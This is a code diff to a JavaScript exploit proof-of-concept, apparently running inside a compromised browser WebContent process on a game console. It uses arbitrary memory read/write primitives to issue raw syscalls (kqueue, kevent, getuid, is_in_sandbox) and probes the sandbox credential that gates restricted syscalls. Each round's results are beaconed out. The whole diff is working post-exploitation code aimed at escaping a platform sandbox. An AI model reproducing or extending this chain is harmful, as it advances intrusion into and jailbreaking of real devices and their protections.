@@ -27,16 +27,21 @@
 // through its own wrapper, the chain reads raw rax: if errno reads 22 here, the two numbers
 // are the same call seen from two layers and there is no capability difference to chase.
 //
+// IDENTITY (last round): getuid() and is_in_sandbox(585). 585 is a no-argument boolean
+// (root vnode compared with rootvnode; findings/VERIFIED_HANDLER_ANALYSIS.md:245) measured 1
+// for the game process. It tells whether this WebContent sits in the same sandbox, which is
+// the credential the EPERM group of syscalls is gated on.
+//
 // ROUND MECHANICS (bench-ext boot.js): round N runs [getpid, ...plan]; round N+1 sees the
 // results as POC_PREV ([0] = getpid, [1] = plan[0], [2] = plan[1]). Re-assignable globals.
 // The kevent add is the only risky call and is beaconed before it fires.
 function kq15e_run() {
   const T = native_context.targets;
   const r = globalThis.POC_ROUND || 0;
-  if (r === 0) globalThis.POC_ROUNDS = 5;
+  if (r === 0) globalThis.POC_ROUNDS = 6;
 
   if (!globalThis.K15E) {
-    globalThis.K15E = { KQUEUE: 0x16a, KQUEUEEX: 0x8d, KEVENT: 0x16b, CLOSE: 6, EV_ADD: 1, EV_ONESHOT: 0x10, kq: 0, add: 'na', e_add: 'na', e_ctl: 'na', ctl: 'na' };
+    globalThis.K15E = { KQUEUE: 0x16a, KQUEUEEX: 0x8d, KEVENT: 0x16b, CLOSE: 6, EV_ADD: 1, EV_ONESHOT: 0x10, IS_IN_SANDBOX: 0x249, kq: 0, add: 'na', e_add: 'na', e_ctl: 'na', ctl: 'na' };
     const K = globalThis.K15E;
     K.ch_add = malloc(0x40);
     for (let i = 0; i < 0x40; i += 4) write32(K.ch_add + i, 0);
@@ -105,7 +110,7 @@ function kq15e_run() {
     // table's 22 (the Lua loader's own wrapper) is the same call seen from another layer.
     plan = [sc(K.KQUEUEEX, [0, 0, 0, 0]), call(T.errno_fn, [])];
     }
-  } else {
+  } else if (r === 4) {
     if (K.done) {
       plan = getpid();                       // kqueue refused: the summary already went out in round 1
     } else {
@@ -122,8 +127,22 @@ function kq15e_run() {
       '|meaning=' + (ctlOk ? meaning : 'UNTRUSTED_errno_path') +
       '|kqx=' + s64(P[1]) + '|errno_kqx=' + x.val + '|alive=1|done=1');
     flush_beacons();
+    // identity of this WebContent, for the credential axis (findings/SESSION_2026-12-14.md
+    // section 5): is_in_sandbox(585) is a 20-instruction boolean with no argument, measured 1
+    // for the game process (findings/SYSENT_PRESENCE_14_10.md). No argument, no risk.
+    plan = [sc(SYSCALL.getpid, []), sc(SYSCALL.getuid, []), sc(K.IS_IN_SANDBOX, [])];
+    }
+  } else if (r === 5) {
+    if (K.done) {
+      plan = getpid();                       // kqueue refused: no identity round was issued
+    } else {
+    beacon('K15E_ID', 'pid=' + s64(P[1]) + '|uid=' + s64(P[2]) + '|is_in_sandbox=' + s64(P[3]) +
+      '|game_process_is_in_sandbox=1|done=1');
+    flush_beacons();
     plan = getpid();
     }
+  } else {
+    plan = getpid();
   }
 
   globalThis.POC_TAGS = ['call0', 'call1'];
@@ -131,7 +150,7 @@ function kq15e_run() {
 }
 
 function kq15e_done() {
-  return (globalThis.POC_ROUND || 0) >= 4;
+  return (globalThis.POC_ROUND || 0) >= 5;
 }
 
 var poc_run = kq15e_run;
